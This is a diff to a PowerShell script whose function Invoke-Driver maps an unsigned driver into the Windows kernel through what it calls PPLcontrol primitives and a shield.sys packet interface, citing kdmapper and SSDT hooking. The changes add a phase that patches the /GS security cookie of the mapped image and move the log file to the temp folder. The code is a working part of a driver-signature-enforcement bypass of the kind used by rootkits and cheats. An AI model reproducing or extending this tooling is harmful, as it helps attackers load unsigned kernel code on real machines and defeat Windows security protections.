@@ -6036,6 +6036,8 @@ function Invoke-Driver {
 <#
 .SYNOPSIS
     Maps an unsigned driver into kernel via PPLcontrol primitives (V3 method).
+    based on origional idea from kdmapper.cpp & use modern logic 
+    Like, ssdt hooking, etc
 
 .DESCRIPTION
     Optimized for minimal kernel round-trips with full crash logging.
@@ -6065,15 +6067,15 @@ function Invoke-Driver {
         [Parameter(Mandatory = $true)]
         [string]$DriverPath,
 
-        [string]$DriverName = "MappedDriver",
+        [string]$DriverName   = "MappedDriver",
         [string]$RegistryPath = "\Registry\Machine\System\CurrentControlSet\Services\Fake",
 
         [string]$DeviceName,                # e.g. "AdvCare opens handle after mapping
         [string]$DevicePrefix = '??',       # namespace prefix: '??' (default) or 'Device'
 
-        [int]$ChunkSize = 0x400,   # shield.sys packet is 0x450, data at 0x50 max 0x400 (1KB)
+        [int]$ChunkSize = 0x400,            # shield.sys packet is 0x450, data at 0x50 max 0x400 (1KB)
 
-        [string]$LogPath = (Join-Path ([Environment]::GetFolderPath('Desktop')) 'MapDriver.log')
+        [string]$LogPath = (Join-Path ([System.IO.Path]::GetTempPath()) 'MapDriver.log')
     )
 
     $osBuild = [int](Get-ItemProperty -Path "HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion" -ErrorAction Stop).CurrentBuild
@@ -6315,6 +6317,52 @@ function Invoke-Driver {
         }
         $State.RelocCount = $RelocCount
         Log ("  Applied {0} relocations" -f $RelocCount) 'OK'
+
+        # ==============================================================
+        # PHASE 3.5 -- Fix /GS Security Cookie (0 kernel calls)
+        # ==============================================================
+
+        $State.Phase = 'PHASE3_5_SECURITY_COOKIE'
+        Log "PHASE 3.5: Checking /GS security cookie..."
+
+        # IMAGE_DIRECTORY_ENTRY_LOAD_CONFIG is DataDirectory[10]
+        $LoadConfigDir = $NT.OptionalHeader.DataDirectory[10]
+
+        if ($LoadConfigDir.VirtualAddress -eq 0 -or $LoadConfigDir.Size -eq 0) {
+            Log "  No LoadConfig directory found (skipping cookie fix)"
+        } else {
+            $LoadConfigRVA = [Int32]$LoadConfigDir.VirtualAddress
+            # In 64-bit IMAGE_LOAD_CONFIG_DIRECTORY64, SecurityCookie is at offset 0x58
+            $CookieVA = [BitConverter]::ToInt64($Image, $LoadConfigRVA + 0x58)
+
+            if ($CookieVA -eq 0) {
+                Log "  SecurityCookie is NULL (skipping cookie fix)"
+            } else {
+                # Convert relocated kernel VA back to local $Image array offset
+                $CookieOffset = [Int32]($CookieVA - $PoolBase)
+
+                if ($CookieOffset -lt 0 -or ($CookieOffset + 8) -gt $ImageSize) {
+                    Log ("  Cookie offset 0x{0:X} out of bounds!" -f $CookieOffset) 'ERROR'
+                    throw "Invalid SecurityCookie offset"
+                }
+
+                $CurrentCookie = [BitConverter]::ToInt64($Image, $CookieOffset)
+                $DefaultCookie = 0x00002B992DDFA232L
+
+                if ($CurrentCookie -ne $DefaultCookie) {
+                    Log ("  Cookie value 0x{0:X} != default 0x{1:X} (already fixed or custom)" -f $CurrentCookie, $DefaultCookie) 'WARN'
+                } else {
+                    # Generate non-default entropy cookie
+                    $NewCookie = $DefaultCookie -bxor ([Int64]$PID) -bxor ([Int64][DateTime]::UtcNow.Ticks -band 0xFFFFFFFFFFFFL)
+                    if ($NewCookie -eq $DefaultCookie -or $NewCookie -eq 0) {
+                        $NewCookie = 0x00002B992DDFA233L
+                    }
+
+                    [Array]::Copy([BitConverter]::GetBytes($NewCookie), 0, $Image, $CookieOffset, 8)
+                    Log ("  Patched SecurityCookie at offset 0x{0:X}: 0x{1:X} -> 0x{2:X}" -f $CookieOffset, $CurrentCookie, $NewCookie) 'OK'
+                }
+            }
+        }
 
         # ==============================================================
         # PHASE 4 -- Resolve imports + patch IAT locally
